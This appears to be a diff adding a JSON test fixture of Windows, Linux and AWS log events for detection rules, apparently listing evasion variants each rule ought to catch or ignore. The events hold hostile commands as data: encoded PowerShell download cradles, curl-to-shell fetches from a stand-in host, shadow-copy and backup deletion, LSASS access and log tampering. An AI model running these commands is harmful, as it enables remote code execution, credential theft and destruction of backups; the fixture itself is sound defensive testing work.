@@ -1,0 +1,661 @@
+{
+  "DET-001": {
+    "caught": [
+      {
+        "name": "PowerShell's -ec alias for -EncodedCommand",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "powershell.exe -nop -w hidden -ec SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAnACkA"
+          }
+        ]
+      },
+      {
+        "name": "-EncodedCommand shortened to -en",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "powershell.exe -en SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAnACkA"
+          }
+        ]
+      },
+      {
+        "name": "the encoded command in quotes",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "powershell.exe -nop -enc \"SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAnACkA\""
+          }
+        ]
+      },
+      {
+        "name": "a short encoded command (whoami is 16 base64 characters)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "powershell.exe -enc dwBoAG8AYQBtAGkA"
+          }
+        ]
+      },
+      {
+        "name": "an en dash instead of a hyphen",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "powershell.exe \u2013enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAnACkA"
+          }
+        ]
+      },
+      {
+        "name": "a slash instead of a hyphen",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "powershell.exe /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAnACkA"
+          }
+        ]
+      },
+      {
+        "name": "a renamed copy of powershell.exe",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Users\\Public\\update.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "update.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAnACkA",
+            "OriginalFileName": "PowerShell.EXE"
+          }
+        ]
+      },
+      {
+        "name": "a parent named ccmexec.exe outside C:\\Windows\\CCM",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Users\\Public\\ccmexec.exe",
+            "CommandLine": "powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAnACkA"
+          }
+        ]
+      }
+    ],
+    "quiet": [
+      {
+        "name": "product written as \"Windows\"",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "Windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAnACkA"
+          }
+        ]
+      },
+      {
+        "name": "-enc after the command has started (it is calc's argument)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "powershell.exe -nop calc -enc dwBoAG8AYQBtAGkA"
+          }
+        ]
+      },
+      {
+        "name": "-enc followed by noise that is not an encoded script",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "powershell.exe -enc AAAAAAAA"
+          }
+        ]
+      }
+    ]
+  },
+  "DET-002": {
+    "caught": [
+      {
+        "name": "LSASS opened with 0x1418 (read access, not on the list)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 10,
+            "SourceImage": "C:\\Users\\bob\\AppData\\Local\\Temp\\x.exe",
+            "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+            "GrantedAccess": "0x1418"
+          }
+        ]
+      },
+      {
+        "name": "LSASS opened with 0x410 (query + read, as a dump tool needs)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 10,
+            "SourceImage": "C:\\Tools\\dump.exe",
+            "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+            "GrantedAccess": "0x410"
+          }
+        ]
+      },
+      {
+        "name": "a tool named msmpeng.exe outside Defender's folder",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 10,
+            "SourceImage": "C:\\Users\\Public\\msmpeng.exe",
+            "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+            "GrantedAccess": "0x1010"
+          }
+        ]
+      }
+    ],
+    "quiet": [
+      {
+        "name": "GrantedAccess with a leading zero, as Sysmon never writes it",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 10,
+            "SourceImage": "C:\\Tools\\x.exe",
+            "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+            "GrantedAccess": "0x01010"
+          }
+        ]
+      },
+      {
+        "name": "LSASS opened without read access (0x1400)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 10,
+            "SourceImage": "C:\\Tools\\x.exe",
+            "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+            "GrantedAccess": "0x1400"
+          }
+        ]
+      }
+    ]
+  },
+  "DET-004": {
+    "caught": [
+      {
+        "name": "five accounts failing 16 seconds apart (never five in 60 s)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 3,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "alice"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:16Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 3,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "bob"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:32Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 3,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "carol"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:48Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 3,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "dave"
+          },
+          {
+            "UtcTime": "2026-10-30T10:01:04Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 3,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "erin"
+          }
+        ]
+      },
+      {
+        "name": "logon type 8 failures (cleartext, e.g. web basic auth)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 8,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "alice"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:02Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 8,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "bob"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:04Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 8,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "carol"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:06Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 8,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "dave"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:08Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 8,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "erin"
+          }
+        ]
+      },
+      {
+        "name": "Kerberos pre-authentication failures (event 4771)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 4771,
+            "Status": "0x18",
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "alice"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:02Z",
+            "product": "windows",
+            "EventID": 4771,
+            "Status": "0x18",
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "bob"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:04Z",
+            "product": "windows",
+            "EventID": 4771,
+            "Status": "0x18",
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "carol"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:06Z",
+            "product": "windows",
+            "EventID": 4771,
+            "Status": "0x18",
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "dave"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:08Z",
+            "product": "windows",
+            "EventID": 4771,
+            "Status": "0x18",
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "erin"
+          }
+        ]
+      }
+    ],
+    "quiet": [
+      {
+        "name": "four failures for one account",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 3,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "x"
+          },
+          {
+            "UtcTime": "2026-10-30T10:00:30Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 3,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "x"
+          },
+          {
+            "UtcTime": "2026-10-30T10:01:00Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 3,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "x"
+          },
+          {
+            "UtcTime": "2026-10-30T10:01:30Z",
+            "product": "windows",
+            "EventID": 4625,
+            "LogonType": 3,
+            "IpAddress": "203.0.113.50",
+            "TargetUserName": "x"
+          }
+        ]
+      }
+    ]
+  },
+  "DET-006": {
+    "caught": [
+      {
+        "name": "wmic with a global switch before the alias",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "CommandLine": "wmic /node:localhost shadowcopy delete"
+          }
+        ]
+      },
+      {
+        "name": "wmic with a where clause",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "CommandLine": "wmic shadowcopy where \"ID='{0}'\" delete"
+          }
+        ]
+      },
+      {
+        "name": "wmic through the WMI class path",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "CommandLine": "wmic path win32_shadowcopy delete"
+          }
+        ]
+      },
+      {
+        "name": "wbadmin deleting the system state backups",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\wbadmin.exe",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "CommandLine": "wbadmin delete systemstatebackup -keepversions:0"
+          }
+        ]
+      },
+      {
+        "name": "bcdedit turning off recovery",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\bcdedit.exe",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "CommandLine": "bcdedit /set {default} recoveryenabled no"
+          }
+        ]
+      }
+    ],
+    "quiet": [
+      {
+        "name": "a command line that is not the Image's",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\notepad.exe",
+            "ParentImage": "C:\\Windows\\explorer.exe",
+            "CommandLine": "\"C:\\Windows\\system32\\vssadmin.exe\" delete shadows /all"
+          }
+        ]
+      },
+      {
+        "name": "echo printing a vssadmin command",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 1,
+            "Image": "C:\\Windows\\System32\\cmd.exe",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "CommandLine": "cmd.exe /c echo \"C:\\Windows\\system32\\vssadmin.exe\" delete shadows"
+          }
+        ]
+      }
+    ]
+  },
+  "DET-007": {
+    "caught": [
+      {
+        "name": "clearing the System log (event 104)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": 104,
+            "Channel": "System",
+            "SubjectUserName": "eve"
+          }
+        ]
+      }
+    ],
+    "quiet": [
+      {
+        "name": "EventID written as the string \"1102\"",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "windows",
+            "EventID": "1102",
+            "Channel": "Security",
+            "SubjectUserName": "eve"
+          }
+        ]
+      }
+    ]
+  },
+  "DET-008": {
+    "caught": [
+      {
+        "name": "piping into /bin/bash by path",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "linux",
+            "EventID": "execve",
+            "CommandLine": "curl -fsSL http://203.0.113.9/i.sh | /bin/bash"
+          }
+        ]
+      },
+      {
+        "name": "sudo with a flag before the shell",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "linux",
+            "EventID": "execve",
+            "CommandLine": "curl -fsSL http://203.0.113.9/i.sh | sudo -E bash"
+          }
+        ]
+      },
+      {
+        "name": "bash's |& pipe",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "linux",
+            "EventID": "execve",
+            "CommandLine": "curl -fsSL http://203.0.113.9/i.sh |& bash"
+          }
+        ]
+      },
+      {
+        "name": "env in front of the shell",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "linux",
+            "EventID": "execve",
+            "CommandLine": "curl -fsSL http://203.0.113.9/i.sh | env bash"
+          }
+        ]
+      },
+      {
+        "name": "ksh instead of sh",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "linux",
+            "EventID": "execve",
+            "CommandLine": "curl -fsSL http://203.0.113.9/i.sh | ksh"
+          }
+        ]
+      },
+      {
+        "name": "a relay stage in the middle of the pipe",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "linux",
+            "EventID": "execve",
+            "CommandLine": "curl -fsSL http://203.0.113.9/i.sh | tee /tmp/i.sh | sh"
+          }
+        ]
+      },
+      {
+        "name": "a decode stage in the middle of the pipe",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "linux",
+            "EventID": "execve",
+            "CommandLine": "curl -fsSL http://203.0.113.9/p | base64 -d | bash"
+          }
+        ]
+      },
+      {
+        "name": "process substitution: bash <(curl ...)",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "linux",
+            "EventID": "execve",
+            "CommandLine": "bash <(curl -fsSL http://203.0.113.9/i.sh)"
+          }
+        ]
+      },
+      {
+        "name": "command substitution: sh -c \"$(curl ...)\"",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "linux",
+            "EventID": "execve",
+            "CommandLine": "sh -c \"$(curl -fsSL http://203.0.113.9/install.sh)\""
+          }
+        ]
+      }
+    ],
+    "quiet": []
+  },
+  "DET-009": {
+    "caught": [
+      {
+        "name": "CloudTrail Lake: StopEventDataStoreIngestion",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "aws",
+            "eventSource": "cloudtrail.amazonaws.com",
+            "eventName": "StopEventDataStoreIngestion",
+            "sourceIPAddress": "198.51.100.4"
+          }
+        ]
+      },
+      {
+        "name": "CloudTrail Lake: DeleteEventDataStore",
+        "events": [
+          {
+            "UtcTime": "2026-10-30T10:00:00Z",
+            "product": "aws",
+            "eventSource": "cloudtrail.amazonaws.com",
+            "eventName": "DeleteEventDataStore",
+            "sourceIPAddress": "198.51.100.4"
+          }
+        ]
+      }
+    ],
+    "quiet": []
+  }
+}
